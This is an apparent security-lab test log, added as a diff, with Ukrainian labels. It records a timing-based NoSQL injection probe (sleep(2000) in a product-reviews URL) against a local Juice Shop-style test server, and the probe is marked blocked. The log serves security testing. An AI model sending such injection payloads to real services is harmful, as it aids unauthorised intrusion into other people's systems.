@@ -1,0 +1,51 @@
+=== V3: затримка sleep(2000) у $where, GET /rest/products/:id/reviews ===
+Час (UTC): 2026-12-29T07:17:35Z
+Цільовий стенд: http://target:3000
+Вердикт: BLOCKED
+Пояснення: Затримки немає (0.02 с, статус 200)
+
+--- Пара 1: GET /rest/products/1/reviews
+>>> REQUEST GET /rest/products/1/reviews HTTP/1.1
+Host: target:3000
+User-Agent: rgr-lab-tester
+Accept: application/json, text/html
+
+<<< RESPONSE HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 395
+ETag: W/"18b-iw0mYpzwDVqXA9JXTSnONwqeWkA"
+Vary: Accept-Encoding
+Date: Tue, 29 Dec 2026 07:17:35 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+(затримка: 0.013 с)
+
+{"status":"success","data":[{"message":"One of my favorites!","author":"admin@juice-sh.op","product":1,"likesCount":0,"likedBy":[],"_id":"Z5SKEvfM7kSTLtr7k","liked":true},{"message":"Great! We'll have an apple party. Everyone brings an apple and - STUFFS IT DOWN EACH OTHER'S THROAT!","author":"basil@juice-sh.op","product":1,"likesCount":0,"likedBy":[],"_id":"gGhL5QZzavhFjEMcu","liked":true}]}
+
+--- Пара 2: GET /rest/products/sleep(2000)/reviews
+>>> REQUEST GET /rest/products/sleep(2000)/reviews HTTP/1.1
+Host: target:3000
+User-Agent: rgr-lab-tester
+Accept: application/json, text/html
+
+<<< RESPONSE HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 30
+ETag: W/"1e-JkPcI+pGj7BBTxOuZTVVIm91zaY"
+Vary: Accept-Encoding
+Date: Tue, 29 Dec 2026 07:17:35 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+(затримка: 0.016 с)
+
+{"status":"success","data":[]}
